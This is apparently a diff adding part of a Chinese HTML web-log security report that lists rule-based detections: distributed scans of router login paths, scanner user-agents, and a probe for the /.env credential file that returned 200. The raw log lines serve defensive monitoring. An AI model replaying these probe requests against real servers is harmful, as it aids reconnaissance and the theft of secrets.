+  <div class="reason">4 个不同 IP 在 3131 秒内请求同一路径 /boaform/adminformLogout//boaform/admin/login.asp，UA 完全一致（97/97 为错误状态码），判断为分布式扫描：各源只发一次，绕开基于单 IP 的限速与封禁。源 IP：203.0.113.40, 203.0.113.124, 203.0.113.92, 198.51.100.187；UA：Mozilla/5.0</div>
+  <pre class="raw">203.0.113.124 - - [11/Dec/2026:04:15:04 +0800] &quot;GET /boaform/adminformLogout//boaform/admin/login.asp HTTP/1.0&quot; 404 531 &quot;-&quot; &quot;Mozilla/5.0&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.156</span>
+    <span class="time">2026-12-11 03:34:24</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）</div>
+  <pre class="raw">192.0.2.156 - - [11/Dec/2026:03:34:24 +0800] &quot;GET /developmentserver/metadatauploader HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.191</span>
+    <span class="time">2026-12-11 03:18:25</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：paloaltonetworks（自动化工具特征；同类请求已合并）</div>
+  <pre class="raw">203.0.113.191 - - [11/Dec/2026:03:18:25 +0800] &quot;GET / HTTP/1.1&quot; 200 2714 &quot;-&quot; &quot;Hello from Palo Alto Networks, find out more about our scans in https://docs-cortex.paloaltonetworks.com/r/1/Cortex-Xpanse/Scanning-activity&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.137</span>
+    <span class="time">2026-12-11 03:10:20</span>
+  </div>
+  <div class="reason">配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env</div>
+  <pre class="raw">198.51.100.137 - - [11/Dec/2026:03:10:20 +0800] &quot;GET /.env HTTP/1.1&quot; 200 827 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.142</span>
+    <span class="time">2026-12-11 02:06:48</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：paloaltonetworks（自动化工具特征；同类请求已合并）</div>
+  <pre class="raw">203.0.113.142 - - [11/Dec/2026:02:06:48 +0800] &quot;GET / HTTP/1.1&quot; 200 2714 &quot;-&quot; &quot;Hello from Palo Alto Networks, find out more about our scans in https://docs-cortex.paloaltonetworks.com/r/1/Cortex-Xpanse/Scanning-activity&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">分布式扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.176</span>
+    <span class="time">2026-12-11 01:38:37</span>
+  </div>
+  <div class="reason">1 个不同 IP 在 0 秒内请求同一路径 /cgi-bin/webapi，UA 完全一致（4/4 为错误状态码），判断为分布式扫描：各源只发一次，绕开基于单 IP 的限速与封禁。源 IP：192.0.2.176；UA：-</div>
+  <pre class="raw">192.0.2.176 - - [11/Dec/2026:01:38:37 +0800] &quot;POST /cgi-bin/webapi HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;-&quot; &quot;rt=0.027&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.98</span>
+    <span class="time">2026-12-11 00:57:36</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：InternetMeasurement（自动化工具特征；同类请求已合并）</div>
+  <pre class="raw">198.51.100.98 - - [11/Dec/2026:00:57:36 +0800] &quot;GET / HTTP/1.1&quot; 200 2714 &quot;-&quot; &quot;Mozilla/5.0 (compatible; InternetMeasurement/1.0; +https://internet-measurement.com/)&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.223</span>
+    <span class="time">2026-12-11 00:33:19</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：paloaltonetworks（自动化工具特征；同类请求已合并）</div>
+  <pre class="raw">203.0.113.223 - - [11/Dec/2026:00:33:19 +0800] &quot;GET /.well-known/security.txt HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Hello from Palo Alto Networks, find out more about our scans in https://docs-cortex.paloaltonetworks.com/r/1/Cortex-Xpanse/Scanning-activity&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div>
+<h2>四、备注</h2><ul><li>文本按 utf-8 解码。</li><li>AI 研判已关闭，仅输出规则检测结果。</li></ul>
+</body></html>
